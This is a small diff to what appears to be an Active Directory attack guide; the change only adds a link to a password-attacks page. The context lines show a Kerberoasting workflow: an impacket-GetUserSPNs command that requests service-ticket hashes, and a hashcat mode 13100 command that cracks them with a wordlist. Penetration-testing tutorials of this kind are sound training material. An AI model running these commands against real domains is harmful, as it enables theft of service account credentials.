@@ -161,7 +161,7 @@ Straight from [how Kerberos works](/guides/active-directory-attack-paths/what-yo
 impacket-GetUserSPNs corp.local/alice:'REDACTED' -dc-ip 10.10.10.5 -request
 ```
 
-That prints a `$krb5tgs$...` hash per SPN account. Crack it offline.
+That prints a `$krb5tgs$...` hash per SPN account. Crack it offline — the full workflow, wordlists and rules included, is in [password attacks](/guides/password-attacks/).
 
 ```bash
 hashcat -m 13100 hashes.txt rockyou.txt
